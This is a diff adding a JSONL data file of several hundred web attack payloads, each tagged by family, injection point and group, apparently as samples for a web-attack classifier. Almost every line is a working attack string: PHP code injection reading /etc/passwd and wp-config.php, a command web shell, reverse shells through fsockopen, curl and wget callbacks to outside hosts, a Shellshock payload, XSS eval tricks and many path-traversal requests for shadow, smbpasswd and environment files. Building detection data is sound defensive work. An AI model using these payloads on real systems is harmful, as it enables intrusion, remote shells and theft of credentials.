@@ -1,0 +1,407 @@
+{"value": "\"-eval(\"window['pro'%2B'mpt'](8)\")-\"", "family": "code", "where": "query", "group": "code\"-eval(\"window['pro' 'mpt'](0)\")-\""}
+{"value": "action=upg_oembed&action=pm_template_preview&html=<?php $file%20%3d%20fopen%20(%22phpinfo-1%2ephp%22,%20%22W%22)%3b%20echo%20fwrite%20($file,%20%22%3c%3fphp%20phpinfo()%3b%20%3f%3e%22)%3b%20fclose%20($file); ?>", "family": "code", "where": "body", "group": "code&action=pm_template_preview&html=<?php $"}
+{"value": "action=upg_oembed&action=pm_template_preview&html=<?php $file%20%3d%20fopen(%22pshell%2ephp%22,%20%22w%22)%3b%20echo%20fwrite($file,%20%22php%20-r%20'$sock%3dfsockopen%20('192%2e168%2e1%2e6'%20,443)%20%3b'%20%2fbin%2fsh%20-i%20%3c83%20%3e83%202-83'%20%3b%22)%3b%20fclose($file); ?>", "family": "code", "where": "body", "group": "code&action=pm_template_preview&html=<?php $"}
+{"value": "php%20-r%20%27$sock=fsockopen(%22192.168.171.129%22,1337);passthru(%22/bin/sh%20%3C", "family": "code", "where": "query", "group": "code'$sock=fsockopen(\"0.0.0.0\",0);passthru(\""}
+{"value": "php%20-r%20%27$sock=fsockopen(%22192.168.171.129%22,1337);popen(%22/bin/sh%20%3C", "family": "code", "where": "query", "group": "code'$sock=fsockopen(\"0.0.0.0\",0);popen(\"/bi"}
+{"value": "'-eval(\"window['pro'%2B'mpt'](8)\")-'", "family": "code", "where": "query", "group": "code'-eval(\"window['pro' 'mpt'](0)\")-'"}
+{"value": "field:exec:system('cat+/etc/passwd');:NULL:NULL", "family": "code", "where": "query", "group": "code('cat /etc/passwd');:null:null"}
+{"value": "+system('curl+https://host70.example/.testing/rce_vuln.txt');:NULL:NULL", "family": "code", "where": "query", "group": "code('curl https://crowdshield.com/.testing/"}
+{"value": "field:exec:system('curl+https://host70.example/.testing/rce_vuln.txt'):NULL:NULL", "family": "code", "where": "query", "group": "code('curl https://crowdshield.com/.testing/"}
+{"value": "field:exec:eval('echo+XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX'):NULL:NULL", "family": "code", "where": "query", "group": "code('echo xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"}
+{"value": "field:exec:system('echo+XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX'):NULL:NULL", "family": "code", "where": "query", "group": "code('echo xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"}
+{"value": "field:exec:eval('ls'):NULL:NULL", "family": "code", "where": "query", "group": "code('ls'):null:null"}
+{"value": "field:exec:exec('ls'):NULL:NULL", "family": "code", "where": "query", "group": "code('ls'):null:null"}
+{"value": "field:exec:system('ls'):NULL:NULL", "family": "code", "where": "query", "group": "code('ls'):null:null"}
+{"value": "field:exec:exec('pwd'):NULL:NULL", "family": "code", "where": "query", "group": "code('pwd'):null:null"}
+{"value": "field:exec:system('pwd'):NULL:NULL", "family": "code", "where": "query", "group": "code('pwd'):null:null"}
+{"value": "field:exec:eval('pwd');:NULL:NULL", "family": "code", "where": "query", "group": "code('pwd');:null:null"}
+{"value": "field:exec:exec('pwd');:NULL:NULL", "family": "code", "where": "query", "group": "code('pwd');:null:null"}
+{"value": "+system('sleep+5');:NULL:NULL", "family": "code", "where": "query", "group": "code('sleep 0');:null:null"}
+{"value": "field:exec:eval('sleep+5');:NULL:NULL", "family": "code", "where": "query", "group": "code('sleep 0');:null:null"}
+{"value": "field:exec:system('wget+https://host70.example/.testing/rce_vuln.txt?req=22fd2w23'):NULL:NULL", "family": "code", "where": "query", "group": "code('wget https://crowdshield.com/.testing/"}
+{"value": "field:exec:system('wget+https://host79.example/.testing/rce_vuln.txt');:NULL:NULL", "family": "code", "where": "query", "group": "code('wget https://xerosecurity.com/.testing"}
+{"value": "field:exec:eval('whoami'):NULL:NULL", "family": "code", "where": "query", "group": "code('whoami'):null:null"}
+{"value": "field:exec:exec('whoami'):NULL:NULL", "family": "code", "where": "query", "group": "code('whoami'):null:null"}
+{"value": "field:exec:exec('whoami');:NULL:NULL", "family": "code", "where": "query", "group": "code('whoami');:null:null"}
+{"value": "field:exec:()++:;;/usr/bin/perl+-e+'print+\\\"Content-Type:+text/plain\\r\\n\\r\\nXSUCCESS!\\\";system(\\\"wget+http://203.0.113.131/.testing/shellshock.txt?vuln=13;curl+http://203.0.113.131/.testing/shellshock.txt?vuln=15;\\\");':NULL:NULL", "family": "code", "where": "query", "group": "code()  :;;/usr/bin/perl -e 'print \\\"content"}
+{"value": "+phpinfo():NULL:NULL", "family": "code", "where": "query", "group": "code():null:null"}
+{"value": "field:phpinfo():NULL:NULL", "family": "code", "where": "query", "group": "code():null:null"}
+{"value": "field:exec:phpinfo();:NULL:NULL", "family": "code", "where": "query", "group": "code();:null:null"}
+{"value": "eval(location.hash.slice(1)%3E", "family": "code", "where": "query", "group": "code(location.hash.slice(0)>"}
+{"value": "eval(URL.slice(-8))>", "family": "code", "where": "query", "group": "code(url.slice(-0))>"}
+{"value": "field:exec:;+system('sleep+5');:NULL:NULL", "family": "code", "where": "query", "group": "code; system('sleep 0');:null:null"}
+{"value": "field:exec:;$@print(md5(RCEVulnerable));:NULL:NULL", "family": "code", "where": "query", "group": "code;$@print(md0(rcevulnerable));:null:null"}
+{"value": "field:exec:;phpinfo():NULL:NULL", "family": "code", "where": "query", "group": "code;phpinfo():null:null"}
+{"value": "field:exec:;phpinfo();//:NULL:NULL", "family": "code", "where": "query", "group": "code;phpinfo();//:null:null"}
+{"value": "field:exec:;system('cat%20/etc/passwd'):NULL:NULL", "family": "code", "where": "query", "group": "code;system('cat /etc/passwd'):null:null"}
+{"value": "<?php\necho file_get_contents(\"/etc/passwd\");\n?>", "family": "code", "where": "form", "group": "code<?php\necho file_get_contents(\"/etc/passw"}
+{"value": "<?php\necho file_get_contents(\"/var/www/wordpress/wp-config.php\");\n?>", "family": "code", "where": "form", "group": "code<?php\necho file_get_contents(\"/var/www/w"}
+{"value": "<?php $file%20%3d%20fopen(%22pshell%2ephp%22,%20%22w%22)%3b%20echo%20fwrite($file,%20%22php%20-r%20'$sock%3dfsockopen%20('192%2e168%2e1%2e6'%20,443)%20%3b'%20%2fbin%2fsh%20-i%20%3c83%20%3e83%202-83'%20%3b%22)%3b%20fclose($file); ?>", "family": "code", "where": "form", "group": "code<?php $file = fopen(\"pshell.php\", \"w\"); "}
+{"value": "<?php %26%26id; ?>", "family": "code", "where": "form", "group": "code<?php &&id; ?>"}
+{"value": "<?php 'id'; ?>", "family": "code", "where": "form", "group": "code<?php 'id'; ?>"}
+{"value": "<?php %3bsystem(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php ;system(\"id\"); ?>"}
+{"value": "<?php %60id%60; ?>", "family": "code", "where": "form", "group": "code<?php `id`; ?>"}
+{"value": "<?php CHMOD(%22index%2ehtml%22,0777)%3b; ?>", "family": "code", "where": "form", "group": "code<?php chmod(\"index.html\",0);; ?>"}
+{"value": "<?php echo \"bye\";", "family": "code", "where": "form", "group": "code<?php echo \"bye\";"}
+{"value": "<?php echo 122;;?>", "family": "code", "where": "form", "group": "code<?php echo 0;;?>"}
+{"value": "<?php echo 1;;?>", "family": "code", "where": "form", "group": "code<?php echo 0;;?>"}
+{"value": "<?php echo%20copy(%22%2fetc%2fpasswd%22,%22%2ftmp%2fpasswd%22)%3b; ?>", "family": "code", "where": "form", "group": "code<?php echo copy(\"/etc/passwd\",\"/tmp/pass"}
+{"value": "<?php ECHO%20FILE_EXISTS(%22index%2ehtml%22)%3b; ?>", "family": "code", "where": "form", "group": "code<?php echo file_exists(\"index.html\");; ?"}
+{"value": "<?php ECHO%20FILE_GET_CONTENTS(%22%2fetc%2fpasswd%22)%3b; ?>", "family": "code", "where": "form", "group": "code<?php echo file_get_contents(\"/etc/passw"}
+{"value": "<?php echo file_get_contents(\"/etc/passwd\"); ?>", "family": "code", "where": "form", "group": "code<?php echo file_get_contents(\"/etc/passw"}
+{"value": "<?php echo file_get_contents(\"/var/log/www/shell.php\"); ?>", "family": "code", "where": "form", "group": "code<?php echo file_get_contents(\"/var/log/w"}
+{"value": "<?php ECHO%20FILE_PUT_CONTENTS(%22index%2ehtml%22,%22HELLO%20WORLD%2e%20TESTING!%22)%3b; ?>", "family": "code", "where": "form", "group": "code<?php echo file_put_contents(\"index.html"}
+{"value": "<?php echo%20file_put_contents(%22index%2ehtml%22,%22Hello%20World%2e%20Testing!%22)%3b; ?>", "family": "code", "where": "form", "group": "code<?php echo file_put_contents(\"index.html"}
+{"value": "<?php EXEC(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php exec(\"id\"); ?>"}
+{"value": "<?php if(isset($_REQUEST['cmd'])){ echo \"<pre>\"; $cmd = ($_REQUEST['cmd']); system($cmd); echo \"</pre>\"; die; }?>", "family": "code", "where": "form", "group": "code<?php if(isset($_request['cmd'])){ echo "}
+{"value": "<?php PASSTHRU(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php passthru(\"id\"); ?>"}
+{"value": "<?php passthru(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php passthru(\"id\"); ?>"}
+{"value": "<?php PASSTHRU('id'); ?>", "family": "code", "where": "form", "group": "code<?php passthru('id'); ?>"}
+{"value": "<?php passthru('id'); ?>", "family": "code", "where": "form", "group": "code<?php passthru('id'); ?>"}
+{"value": "<?php PHPINFO()%3bid; ?>", "family": "code", "where": "form", "group": "code<?php phpinfo();id; ?>"}
+{"value": "<?php PHPINFO()%3bSYSTEM('id'); ?>", "family": "code", "where": "form", "group": "code<?php phpinfo();system('id'); ?>"}
+{"value": "<?php phpinfo()%3bsystem('id'); ?>", "family": "code", "where": "form", "group": "code<?php phpinfo();system('id'); ?>"}
+{"value": "<?php PRINT_R($_POST)%3bSYSTEM('id'); ?>", "family": "code", "where": "form", "group": "code<?php print_r($_post);system('id'); ?>"}
+{"value": "<?php print_r(glob(%22%2a%2ehtml%22))%3b; ?>", "family": "code", "where": "form", "group": "code<?php print_r(glob(\"*.html\"));; ?>"}
+{"value": "<?php readfile(%22%2fetc%2fpasswd%22)%3b; ?>", "family": "code", "where": "form", "group": "code<?php readfile(\"/etc/passwd\");; ?>"}
+{"value": "<?php READFILE(%22index%2ehtml%22); ?>", "family": "code", "where": "form", "group": "code<?php readfile(\"index.html\"); ?>"}
+{"value": "<?php readfile(%2fetc%2fpasswd; ?>", "family": "code", "where": "form", "group": "code<?php readfile(/etc/passwd; ?>"}
+{"value": "<?php SHELL%20EXEC(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php shell exec(\"id\"); ?>"}
+{"value": "<?php shell%20exec(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php shell exec(\"id\"); ?>"}
+{"value": "field:exec:<?php+system(\"curl+https://host70.example/.testing/rce_vuln.txt?method=phpsystem_get\");?>:NULL:NULL", "family": "code", "where": "query", "group": "code<?php system(\"curl https://crowdshield.c"}
+{"value": "field:exec:<?php+system(\"curl+https://host70.example/.testing/rce_vuln.txt?req=df2fkjj\");?>:NULL:NULL", "family": "code", "where": "query", "group": "code<?php system(\"curl https://crowdshield.c"}
+{"value": "<?php system(%22id%22); ?>", "family": "code", "where": "form", "group": "code<?php system(\"id\"); ?>"}
+{"value": "field:exec:<?php+system(\"sleep+10\");?>:NULL:NULL", "family": "code", "where": "query", "group": "code<?php system(\"sleep 0\");?>:null:null"}
+{"value": "field:exec:<?php+system(\"wget+https://host70.example/.testing/rce_vuln.txt?method=phpsystem_get\");?>:NULL:NULL", "family": "code", "where": "query", "group": "code<?php system(\"wget https://crowdshield.c"}
+{"value": "<?php system('cat%20%2fetc%2fpasswd')%3b; ?>", "family": "code", "where": "form", "group": "code<?php system('cat /etc/passwd');; ?>"}
+{"value": "<?php system('id'); ?>", "family": "code", "where": "form", "group": "code<?php system('id'); ?>"}
+{"value": "<?php SYSTEM('id')%3bPHPINFO(); ?>", "family": "code", "where": "form", "group": "code<?php system('id');phpinfo(); ?>"}
+{"value": "field:exec:|+phpinfo():NULL:NULL", "family": "code", "where": "query", "group": "code| phpinfo():null:null"}
+{"value": "<?php $file%20%3d%20fopen%20(%22upload2%2ephp%22,%20%22w%22)%3b%20echo%20fwrite($file,%20'%3chtml%3e%3cform%20action%3d%22upload2%2ephp%22%20method%3d%22post%22%20enctype%3d%22multipart%2fform-data%22%3eSelect%20image%20to%20upload%3b%20%3cinput%20type%3d%22file%22%20name%3d%22fileToUpload%22%20id%3d%22fileToUpload%22%3e%3cinput%20type%3d%22submit%22%20value%3d%22Upload%22%20name%3d%22submit%22%3e%3c%2fform%3e%3c%2fhtml%3e%3c%3fphp%20if(%20isset%20($_POST[%22submit%22]))%7b%20$file_name%20%3d%20$_FILES[%22fileToUpload%22]%20[%22name%22]%3b%20$file_tmp_name%20%3d%20$FILES[%22fIleToUpload%22(%22tmpname%22]%3b%20if%20(move%20uploaded_file($file_tmp_%20name,%20%22%20%2e%2f%22%20%2e%20$file_name))%20%7b%20echo%20%22ok%22%3b%20%7d%20%7d%20%3f%3e')%3b%20fclose($file); ?>", "family": "code", "where": "form", "group": "xss<?php $file = fopen (\"upload0.php\", \"w\")"}
+{"value": "%2Fscripts%2Fsimple.php%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Finfo.php", "family": "path", "where": "form", "group": "path../../../../../../../../../../../../info"}
+{"value": "%2Fscripts%2Fsimple.php%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Finfo.php", "family": "path", "where": "form", "group": "path../../../../../../../../../../../info.ph"}
+{"value": "../../../../../../../../..%2fetc%2fsensors3%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/T.conf"}
+{"value": "../../../../../../../../..%2fetc%2fapache22%2fconf%2fhttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/T/conf/ht"}
+{"value": "../../../../../../../../..%2fetc%2fapache%2fhttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache/ht"}
+{"value": "../../../../../../../../../etc/apache2/apache2.conf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache0/a"}
+{"value": "../../../../../../../../../etc/apache2/envvars", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache0/e"}
+{"value": "../../../../../../../../..%2fetc%2fapache2%2fmods-available%2fdeflate%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache0/m"}
+{"value": "../../../../../../../../..%2fetc%2fapache2%2fmods-available%2fssl%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache0/m"}
+{"value": "../../../../../../../../..%2fetc%2fapache2%2fmods-enabled%2falias%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache0/m"}
+{"value": "../../../../../../../../..%2fetc%2fapache2%2fsites-enabled%2f000-default", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/apache0/s"}
+{"value": "../../../../../../../../..%2fetc%2fbash%2ebashrc", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/bash.bash"}
+{"value": "../../../../../../../../..%2fetc%2fbluetooth%2finput%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/bluetooth"}
+{"value": "../../../../../../../../..%2fetc%2fchkrootkit%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/chkrootki"}
+{"value": "../../../../../../../../..%2fetc%2fchrootUsers", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/chrootuse"}
+{"value": "../../../../../../../../..%2fetc%2fclamav%2fclamd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/clamav/cl"}
+{"value": "../../../../../../../../..%2fetc%2fcups%2fcupsd%2econf%2edefault", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/cups/cups"}
+{"value": "../../../../../../../../..%2fetc%2fdebconf%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/debconf.c"}
+{"value": "../../../../../../../../../etc/group", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/group"}
+{"value": "../../../../../../../../..%2fetc%2fgroup-", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/group-"}
+{"value": "../../../../../../../../..%2fetc%2fhttpd%2fapache%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/httpd/apa"}
+{"value": "../../../../../../../../..%2fetc%2fhttpd%2fapache2%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/httpd/apa"}
+{"value": "../../../../../../../../..%2fetc%2fhttpd%2fconf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/httpd/con"}
+{"value": "../../../../../../../../..%2fetc%2fhttpd%2fconf%2ed", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/httpd/con"}
+{"value": "../../../../../../../../..%2fetc%2fhttpd%2fconf%2ed%2fphp%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/httpd/con"}
+{"value": "../../../../../../../../..%2fetc%2fhttpd%2fphp%2eini", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/httpd/php"}
+{"value": "../../../../../../../../..%2fetc%2flogrotate%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/logrotate"}
+{"value": "../../../../../../../../..%2fetc%2flogrotate%2ed%2fftp", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/logrotate"}
+{"value": "../../../../../../../../..%2fetc%2fmtools%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/mtools.co"}
+{"value": "../../../../../../../../..%2fetc%2fmuddleftpd%2ecom", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/muddleftp"}
+{"value": "../../../../../../../../..%2fetc%2fmuddleftpd%2fmuddleftpd%2epasswd", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/muddleftp"}
+{"value": "../../../../../../../../..%2fetc%2fmuddleftpd%2fmudlogd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/muddleftp"}
+{"value": "../../../../../../../../..%2fetc%2fnetworks", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/networks"}
+{"value": "../../../../../../../../..%2fetc%2fphp%2fapache%2fphp%2eini", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/php/apach"}
+{"value": "../../../../../../../../..%2fetc%2fphp4%2e4%2ffcgi%2fphp%2eini", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/php0.0/fc"}
+{"value": "../../../../../../../../..%2fetc%2fpostgresql%2fpg_hba%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/postgresq"}
+{"value": "../../../../../../../../..%2fetc%2fproftpd%2fmodules%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/proftpd/m"}
+{"value": "../../../../../../../../..%2fetc%2fredhat-release", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/redhat-re"}
+{"value": "../../../../../../../../..%2fetc%2fsecurity%2ftime%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/security/"}
+{"value": "../../../../../../../../..%2fetc%2fshadow-", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/shadow-"}
+{"value": "../../../../../../../../..%2fetc%2fsmbpasswd", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/smbpasswd"}
+{"value": "../../../../../../../../..%2fetc%2ftsocks%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/tsocks.co"}
+{"value": "../../../../../../../../..%2fetc%2fX11%2fxorg%2econf-vesa", "family": "path", "where": "query", "group": "path../../../../../../../../../etc/x0/xorg.c"}
+{"value": "../../../../../../../../..%2fhome%2fuser%2flighttpd%2flighttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../home/user/lig"}
+{"value": "../../../../../../../../..%2fopt%2fapache%2fapache2%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../opt/apache/ap"}
+{"value": "../../../../../../../../..%2fopt%2fxampp%2flogs%2faccess%2elog", "family": "path", "where": "query", "group": "path../../../../../../../../../opt/xampp/log"}
+{"value": "../../../../../../../../..%2fopt%2fxampp%2flogs%2faccess_log", "family": "path", "where": "query", "group": "path../../../../../../../../../opt/xampp/log"}
+{"value": "../../../../../../../../..%2fPostgreSQL%2flog%2fpgadmin%2elog", "family": "path", "where": "query", "group": "path../../../../../../../../../postgresql/lo"}
+{"value": "../../../../../../../../..%2fprivate%2fetc%2fhttpd%2fapache2%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../private/etc/h"}
+{"value": "../../../../../../../../..%2fproc%2fmeminfo", "family": "path", "where": "query", "group": "path../../../../../../../../../proc/meminfo"}
+{"value": "../../../../../../../../../proc/self/arch_status", "family": "path", "where": "query", "group": "path../../../../../../../../../proc/self/arc"}
+{"value": "../../../../../../../../..%2fproc%2fself%2fenviron", "family": "path", "where": "query", "group": "path../../../../../../../../../proc/self/env"}
+{"value": "../../../../../../../../../proc/self/environ", "family": "path", "where": "query", "group": "path../../../../../../../../../proc/self/env"}
+{"value": "../../../../../../../../..%2froot%2f%2eksh_history", "family": "path", "where": "query", "group": "path../../../../../../../../../root/.ksh_his"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fapache22%2fhttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/T/h"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fapache2%2fconf%2fvhosts%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/apa"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fetc%2fapache%2fvhosts%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/etc"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fetc%2fapache2%2fconf%2fhttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/etc"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fetc%2flighttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/etc"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fetc%2fnginx%2fnginx%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/etc"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fetc%2fphp%2eini", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/etc"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fjakarta%2fdist%2ftomcat%2fconf%2fserver%2exml", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/jak"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fjakarta%2fdist%2ftomcat%2flogs%2fmod_jk%2elog", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/jak"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2flib%2fphp%2eini", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/lib"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2flighttpd%2fconf%2flighttpd%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/lig"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fmysql%2fdata%2f%7bHOST%7d%2eerr", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/mys"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fpgsql%2fdata%2fpasswd", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/pgs"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fpgsql%2fdata%2fpg_log", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/pgs"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fphp%2fapache%2econf", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/php"}
+{"value": "../../../../../../../../..%2fusr%2flocal%2fpsa%2fadmin%2fconf%2fphp%2eini", "family": "path", "where": "query", "group": "path../../../../../../../../../usr/local/psa"}
+{"value": "../../../../../../../../../var/www", "family": "path", "where": "query", "group": "path../../../../../../../../../var/www"}
